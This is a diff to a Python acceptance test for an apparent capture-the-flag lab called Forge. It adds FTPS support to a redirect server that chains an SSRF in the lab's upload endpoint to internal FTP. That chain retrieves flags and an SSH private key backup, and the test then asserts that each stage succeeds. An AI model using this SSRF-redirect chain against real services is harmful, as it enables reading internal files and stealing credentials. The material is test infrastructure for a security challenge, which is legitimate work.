@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """Network-only Forge acceptance: SSRF Flag -> FTP Flag/key -> SSH Flag -> root PDB Flag."""
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
-from urllib.parse import urlsplit, parse_qs, quote
+from urllib.parse import urlsplit, parse_qs, urlencode
 from threading import Thread
 from io import StringIO
 import os
@@ -24,12 +24,13 @@ class Redirector(BaseHTTPRequestHandler):
         path = urlsplit(self.path)
         if path.path == "/announcements":
             location = "http://admin.forge.test/announcements"
-        elif path.path in {"/ftp", "/key"}:
+        elif path.path in {"/ftp", "/ftps", "/key"}:
             query = parse_qs(path.query)
-            default_file = "ftp.txt" if path.path == "/ftp" else "backup/ssh_key"
+            default_file = "backup/ssh_key" if path.path == "/key" else "ftp.txt"
             filename = query.get("file", [default_file])[0]
-            ftp_url = f"ftp://{REDIRECT_USER}:{REDIRECT_PASS}@127.0.0.1/{filename}"
-            location = "http://admin.forge.test/upload?u=" + quote(ftp_url, safe=":/@")
+            scheme = "ftps" if path.path == "/ftps" else "ftp"
+            ftp_url = f"{scheme}://{REDIRECT_USER}:{REDIRECT_PASS}@127.0.0.1/{filename}"
+            location = "http://admin.forge.test/upload?" + urlencode({"u": ftp_url})
         else:
             self.send_error(404)
             return
@@ -116,6 +117,9 @@ def main():
 
         ftp_flag = public_upload(f"http://forge-player:{CALLBACK_PORT}/ftp?file=ftp.txt").strip()
         assert ftp_flag == EXPECTED_FTP, f"FTP stage Flag mismatch: {ftp_flag!r}"
+        ftps_flag = public_upload(f"http://forge-player:{CALLBACK_PORT}/ftps?file=ftp.txt").strip()
+        assert ftps_flag == EXPECTED_FTP, f"explicit FTPS retrieval mismatch: {ftps_flag!r}"
+        print("PASS: real FTP and explicit FTPS retrieval both work", flush=True)
         private_key = public_upload(f"http://forge-player:{CALLBACK_PORT}/key?file=backup%2Fssh_key")
         assert "BEGIN OPENSSH PRIVATE KEY" in private_key
         print("PASS: real urllib FTP handler retrieves second-stage Flag and SSH key backup", flush=True)
